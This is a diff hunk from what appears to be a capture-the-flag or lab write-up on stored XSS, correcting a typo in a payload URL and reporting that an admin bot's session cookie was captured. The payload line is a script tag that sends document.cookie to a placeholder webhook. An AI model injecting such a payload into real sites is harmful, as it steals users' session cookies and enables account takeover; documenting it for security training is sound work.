@@ -45,7 +45,7 @@ This is "noise" for a few likely reasons:
 **Payload submitted:**
 
 ```html
-<script>new Image().src = "https:/WEBHOOK-UNIQUE-URL/exfil?data=" + encodeURIComponent(document.cookie);</script>
+<script>new Image().src = "https://WEBHOOK-UNIQUE-URL/exfil?data=" + encodeURIComponent(document.cookie);</script>
 ```
 
 **Result:** This hit landed from a different IP/location and Request ID than the Step 2 hit, and the captured `data` parameter contained `ADMIN_COOKIE=URL-Encoded` — a real, named admin session cookie value which is url encoded, not generic analytics noise. This confirms the stored XSS was triggered by the **admin's browser/bot visiting the forum**, and the payload successfully exfiltrated their session cookie to the attacker-controlled webhook.
